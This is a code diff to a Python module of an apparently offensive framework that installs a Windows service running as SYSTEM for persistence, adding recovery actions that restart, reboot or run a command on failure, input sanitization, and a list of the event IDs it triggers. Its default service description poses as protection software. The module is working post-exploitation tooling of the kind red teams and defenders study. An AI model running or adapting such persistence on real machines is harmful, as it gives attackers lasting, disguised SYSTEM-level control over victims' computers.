@@ -15,9 +15,19 @@ OPSEC considerations:
       mechanisms.  It generates:
       * Security Event ID 4697 (A service was installed in the system)
       * System Event ID 7045 (A new service was installed)
-      * Sysmon Event ID 1, 13 (process creation, registry modification)
+      * Sysmon Event ID 1 (sc.exe process creation)
+      * Sysmon Event ID 13 (registry modification under Services key)
+      * Sysmon Event ID 7 (DLL/image load when service starts)
     - EDR products and Windows Defender actively monitor ``sc.exe`` usage.
     - The service is visible in ``services.msc`` and via ``sc query``.
+
+Detection surface:
+    - Security Event ID 4697 (service installation)
+    - System Event ID 7045 (new service installed)
+    - Sysmon Event ID 1 (sc.exe process creation)
+    - Sysmon Event ID 7 (image loaded by service host)
+    - Sysmon Event ID 13 (registry key modification)
+    - Registry: ``HKLM\\SYSTEM\\CurrentControlSet\\Services\\<ServiceName>``
 
 Prerequisites:
     - Local Administrator access is required.
@@ -47,6 +57,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -60,6 +71,14 @@ _START_TYPE_MAP = {
 
 _SERVICE_REG_KEY = r"HKLM\SYSTEM\CurrentControlSet\Services"
 
+# Failure action strings for sc.exe failure configuration
+_FAILURE_ACTION_MAP = {
+    "restart": "restart",
+    "reboot": "reboot",
+    "run_command": "run",
+    "none": "",
+}
+
 
 class ServicePersistence(BaseModule):
     """Establish persistence by installing a Windows service.
@@ -68,13 +87,19 @@ class ServicePersistence(BaseModule):
     and a configurable start type.  The service runs as SYSTEM and can be
     configured to auto-start at boot for reliable persistence.
 
+    Features:
+        - Configurable service recovery (failure) actions for resilience.
+        - Input sanitization for service name and binary path.
+        - Proper ``sc.exe`` syntax with ``binPath=``, ``start=``, etc.
+
     Workflow:
         1. Verify Administrator privileges.
         2. Check for existing services with the same name.
         3. Create the service with ``sc create``.
-        4. Optionally set a description.
-        5. Verify the service was created with ``sc query``.
-        6. Record the artifact for cleanup.
+        4. Configure failure/recovery actions.
+        5. Optionally set a description.
+        6. Verify the service was created with ``sc query``.
+        7. Record the artifact for cleanup.
     """
 
     # -- Module metadata ----------------------------------------------------
@@ -98,9 +123,9 @@ class ServicePersistence(BaseModule):
     opsec_artifacts = [
         "Service creation (Security Event ID 4697)",
         "Service installed (System Event ID 7045)",
-        "Registry modification under HKLM\\SYSTEM\\CurrentControlSet\\Services",
-        "Service binary process creation (Sysmon Event ID 1)",
+        "Registry modification under HKLM\\SYSTEM\\CurrentControlSet\\Services (Sysmon Event ID 13)",
         "sc.exe process creation (Sysmon Event ID 1)",
+        "Service binary image load (Sysmon Event ID 7)",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = True
@@ -160,6 +185,30 @@ class ServicePersistence(BaseModule):
             required=False,
             default="Provides real-time protection and health monitoring.",
         )
+        self.register_option(
+            name="FAILURE_ACTION",
+            description=(
+                "Action on service failure (restart/reboot/run_command/none)"
+            ),
+            option_type=OptionType.ENUM,
+            required=False,
+            default="restart",
+            choices=["restart", "reboot", "run_command", "none"],
+        )
+        self.register_option(
+            name="FAILURE_RESET_SECONDS",
+            description="Time in seconds after which to reset failure count",
+            option_type=OptionType.INTEGER,
+            required=False,
+            default=86400,
+        )
+        self.register_option(
+            name="FAILURE_DELAY_MS",
+            description="Delay in milliseconds before failure action is taken",
+            option_type=OptionType.INTEGER,
+            required=False,
+            default=5000,
+        )
 
     # ======================================================================
     # Lifecycle
@@ -198,10 +247,18 @@ class ServicePersistence(BaseModule):
                     details="Service creation requires Administrator privileges"
                 )
 
+            # Sanitize service name for query
+            try:
+                sanitized_name = sanitize_command_arg(service_name)
+            except ValueError as exc:
+                return CheckResult.not_vulnerable(
+                    details=f"Invalid service name: {exc}"
+                )
+
             # Service name collision
             stdout, _, rc = await self._exec(
                 session,
-                f'sc query "{service_name}" 2>nul',
+                f'sc query "{sanitized_name}" 2>nul',
             )
             if rc == 0 and "service_name" in stdout.lower():
                 return CheckResult(
@@ -231,10 +288,12 @@ class ServicePersistence(BaseModule):
 
         Steps:
             1. Verify Administrator access.
-            2. Create the service with ``sc create``.
-            3. Set the service description.
-            4. Verify the service with ``sc query``.
-            5. Record artifacts.
+            2. Sanitize inputs.
+            3. Create the service with ``sc create``.
+            4. Configure failure recovery actions.
+            5. Set the service description.
+            6. Verify the service with ``sc query``.
+            7. Record artifacts.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
@@ -255,6 +314,21 @@ class ServicePersistence(BaseModule):
         binary_path = self.get_option("BINARY_PATH")
         start_type = str(self.get_option("START_TYPE")).lower()
         description = self.get_option("DESCRIPTION") or ""
+        failure_action = str(self.get_option("FAILURE_ACTION") or "restart").lower()
+        failure_reset = self.get_option("FAILURE_RESET_SECONDS") or 86400
+        failure_delay = self.get_option("FAILURE_DELAY_MS") or 5000
+
+        # Sanitize user-supplied inputs
+        try:
+            service_name = sanitize_command_arg(service_name)
+            binary_path = sanitize_command_arg(binary_path)
+            display_name = sanitize_command_arg(display_name)
+            if description:
+                description = sanitize_command_arg(description)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
 
         self._service_name = service_name
         sc_start = _START_TYPE_MAP.get(start_type, "auto")
@@ -264,6 +338,7 @@ class ServicePersistence(BaseModule):
         output_lines.append(f"[*] Binary path    : {binary_path}")
         output_lines.append(f"[*] Start type     : {start_type} ({sc_start})")
         output_lines.append(f"[*] Description    : {description}")
+        output_lines.append(f"[*] Failure action : {failure_action}")
         output_lines.append("")
 
         try:
@@ -314,6 +389,7 @@ class ServicePersistence(BaseModule):
             output_lines.append("")
 
             # Create service
+            # Note: sc.exe requires a space after each "keyword=" parameter
             output_lines.append("[*] Creating service ...")
             create_cmd = (
                 f'sc create "{service_name}" '
@@ -368,6 +444,32 @@ class ServicePersistence(BaseModule):
             )
             output_lines.append("")
 
+            # Configure failure/recovery actions
+            if failure_action and failure_action != "none":
+                output_lines.append("[*] Configuring service recovery actions ...")
+                sc_action = _FAILURE_ACTION_MAP.get(failure_action, "restart")
+                # sc failure: actions format is type/delay_ms/type/delay_ms/...
+                # Configure 3 failure actions (1st, 2nd, subsequent)
+                failure_cmd = (
+                    f'sc failure "{service_name}" '
+                    f'reset= {failure_reset} '
+                    f'actions= {sc_action}/{failure_delay}'
+                    f'/{sc_action}/{failure_delay}'
+                    f'/{sc_action}/{failure_delay}'
+                )
+                stdout, _, rc = await self._exec(session, failure_cmd)
+                if rc == 0 or "SUCCESS" in stdout.upper():
+                    output_lines.append(
+                        f"[+] Failure recovery configured: "
+                        f"{sc_action} after {failure_delay}ms delay, "
+                        f"reset after {failure_reset}s"
+                    )
+                else:
+                    output_lines.append(
+                        "[!] Failed to configure recovery actions (non-critical)"
+                    )
+                output_lines.append("")
+
             # Set description
             if description:
                 output_lines.append("[*] Setting service description ...")
@@ -407,10 +509,18 @@ class ServicePersistence(BaseModule):
             output_lines.append(f"    Start type  : {start_type}")
             output_lines.append("    Context     : NT AUTHORITY\\SYSTEM")
             output_lines.append(f"    Binary      : {binary_path}")
+            output_lines.append(f"    Recovery    : {failure_action}")
             output_lines.append(
                 f"    Cleanup     : sc stop \"{service_name}\" && "
                 f"sc delete \"{service_name}\""
             )
+            output_lines.append("")
+            output_lines.append("[*] Detection surface:")
+            output_lines.append("    - Security Event ID 4697 (service installed)")
+            output_lines.append("    - System Event ID 7045 (new service)")
+            output_lines.append("    - Sysmon Event ID 1 (sc.exe process)")
+            output_lines.append("    - Sysmon Event ID 7 (service binary loaded)")
+            output_lines.append("    - Sysmon Event ID 13 (registry modification)")
 
         except Exception as exc:
             return ModuleResult.failure(
@@ -434,6 +544,9 @@ class ServicePersistence(BaseModule):
                 "start_type": start_type,
                 "description": description,
                 "run_as": "NT AUTHORITY\\SYSTEM",
+                "failure_action": failure_action,
+                "failure_reset_seconds": failure_reset,
+                "failure_delay_ms": failure_delay,
             },
             artifacts_created=artifacts,
             mitre_techniques_used=["T1543.003"],
